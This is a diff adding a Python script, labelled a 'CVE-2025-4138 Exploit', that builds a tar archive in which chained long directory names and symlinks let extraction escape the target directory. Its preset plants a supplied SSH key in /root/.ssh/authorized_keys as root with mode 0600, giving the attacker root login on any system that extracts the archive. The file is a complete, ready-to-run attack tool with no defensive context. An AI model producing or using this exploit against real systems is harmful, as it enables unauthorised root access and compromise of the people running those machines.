@@ -1,0 +1,80 @@
+import tarfile
+import io
+import os
+import sys
+import argparse
+
+DIR_COMP_LEN = 247
+CHAIN_STEPS = "abcdefghijklmnop"
+LONG_LINK_LEN = 254
+
+def build_exploit_tar(tar_path, target_file, payload, file_mode=0o644):
+    comp = "d" * DIR_COMP_LEN
+    inner_path = ""
+    
+    with tarfile.open(tar_path, "w") as tar:
+        for step_char in CHAIN_STEPS:
+            d = tarfile.TarInfo(name=os.path.join(inner_path, comp))
+            d.type = tarfile.DIRTYPE
+            tar.addfile(d)
+            
+            s = tarfile.TarInfo(name=os.path.join(inner_path, step_char))
+            s.type = tarfile.SYMTYPE
+            s.linkname = comp
+            tar.addfile(s)
+            
+            inner_path = os.path.join(inner_path, comp)
+        
+        short_chain = "/".join(CHAIN_STEPS)
+        link_name = os.path.join(short_chain, "l" * LONG_LINK_LEN)
+        
+        pivot = tarfile.TarInfo(name=link_name)
+        pivot.type = tarfile.SYMTYPE
+        pivot.linkname = "../" * len(CHAIN_STEPS)
+        tar.addfile(pivot)
+        
+        target_dir = os.path.dirname(target_file)
+        target_basename = os.path.basename(target_file)
+        
+        depth = 8
+        escape_linkname = (
+            link_name + "/" + ("../" * depth) + target_dir.lstrip("/")
+        )
+        
+        esc = tarfile.TarInfo(name="escape")
+        esc.type = tarfile.SYMTYPE
+        esc.linkname = escape_linkname
+        tar.addfile(esc)
+        
+        payload_entry = tarfile.TarInfo(name=f"escape/{target_basename}")
+        payload_entry.type = tarfile.REGTYPE
+        payload_entry.size = len(payload)
+        payload_entry.mode = file_mode
+        payload_entry.uid = 0
+        payload_entry.gid = 0
+        tar.addfile(payload_entry, fileobj=io.BytesIO(payload))
+    
+    print(f"[+] Exploit tar: {tar_path}")
+    print(f"[+] Target: {target_file}")
+    print(f"[+] Payload size: {len(payload)} bytes")
+
+def main():
+    parser = argparse.ArgumentParser(description="CVE-2025-4138 Exploit")
+    parser.add_argument("--tar-out", "-o", required=True)
+    parser.add_argument("--preset", "-p", choices=["ssh-key"])
+    parser.add_argument("--payload", "-P", required=True)
+    args = parser.parse_args()
+    
+    if args.preset == "ssh-key":
+        target_file = "/root/.ssh/authorized_keys"
+        file_mode = 0o600
+        
+        with open(os.path.expanduser(args.payload), "rb") as f:
+            payload = f.read()
+        if not payload.endswith(b"\n"):
+            payload += b"\n"
+    
+    build_exploit_tar(args.tar_out, target_file, payload, file_mode)
+
+if __name__ == "__main__":
+    main()
